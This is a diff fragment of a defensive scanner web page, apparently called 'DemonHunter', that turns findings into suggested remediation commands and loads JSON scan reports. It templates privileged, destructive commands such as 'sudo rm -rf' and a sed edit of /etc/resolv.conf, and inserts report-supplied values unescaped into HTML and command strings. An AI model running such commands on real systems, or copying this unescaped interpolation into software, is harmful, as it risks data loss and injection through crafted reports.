+      else if (f.type === 'port') { label = `Block port ${f.port} (${f.description})`; cmd = `sudo iptables -A INPUT -p tcp --dport ${f.port} -j DROP && sudo iptables -A OUTPUT -p tcp --dport ${f.port} -j DROP`; }
+      else if (f.type === 'dns') { label = `Remove suspicious DNS: ${f.server}`; cmd = `sudo sed -i '/nameserver ${f.server}/d' /etc/resolv.conf`; }
+      else if (f.type === 'cron') { label = 'Edit suspicious crontab'; cmd = 'crontab -e'; }
+      else if (f.type === 'tmp_exec') { label = `Remove executable: ${f.path}`; cmd = `sudo rm -rf "${f.path}"`; }
+      else if (f.type === 'world_writable') { label = `Fix permissions: ${f.path}`; cmd = `sudo chmod o-w "${f.path}"`; }
+      else if (f.type === 'service') { const s = (f.line||'').split(' ')[0]; label = `Disable suspicious service`; cmd = `sudo systemctl stop ${s} && sudo systemctl disable ${s}`; }
+      else { label = f.type; cmd = '# Manual investigation required'; }
+      return `<div class="exorcise-cmd"><div class="exorcise-cmd-label">${label}</div><div class="exorcise-cmd-code">$ ${cmd}</div></div>`;
+    }).join('');
+  }
+  document.getElementById('exorcise-modal').classList.add('open');
+}
+
+function clearAll() {
+  allFindings = [];
+  ['m-score','m-total','m-critical','m-duration'].forEach(id => document.getElementById(id).textContent = '—');
+  ['proc-findings','net-findings','svc-findings','file-findings'].forEach(id => {
+    document.getElementById(id).innerHTML = '<div style="color:var(--text-dim);font-size:.75rem;padding:1rem;text-align:center">Run a scan to detect demons</div>';
+  });
+  ['proc-count','net-count','svc-count','file-count'].forEach(id => document.getElementById(id).textContent = '0 findings');
+  document.getElementById('threat-bar-section').style.display = 'none';
+  document.getElementById('exorcise-btn').disabled = true;
+  document.getElementById('terminal').innerHTML = '<div class="t-info">> System cleared. Awaiting command...</div>';
+  setStatus('IDLE', 'green');
+}
+
+// Report loading
+function handleFile(file) {
+  if (!file) return;
+  const reader = new FileReader();
+  reader.onload = (e) => {
+    try {
+      const report = JSON.parse(e.target.result);
+      termLog('t-ok', `> Report loaded: ${file.name}`);
+      termLog('t-info', `> Timestamp: ${report.timestamp}`);
+      if (report.findings) finalizeScan(report.findings, 0);
+      setMode('hunt');
+    } catch(err) {
+      termLog('t-err', `> Error parsing report: ${err.message}`);
+    }
+  };
+  reader.readAsText(file);
+}
+
+function handleDrop(ev) {
+  ev.preventDefault();
+  document.getElementById('upload-zone').classList.remove('drag');
+  const file = ev.dataTransfer.files[0];
+  if (file) handleFile(file);
+}
+
+// Keyboard shortcut
+document.addEventListener('keydown', (e) => {
+  if (e.key === 'F5' || (e.ctrlKey && e.key === 'r')) { e.preventDefault(); runScan(); }
+});
+
+// Auto-demo on load
+setTimeout(() => {
+  termLog('t-info', '> DemonHunter UI ready. Press [RUN FULL SCAN] or F5 to scan.');
+}, 500);
+</script>
+</body>
+</html>
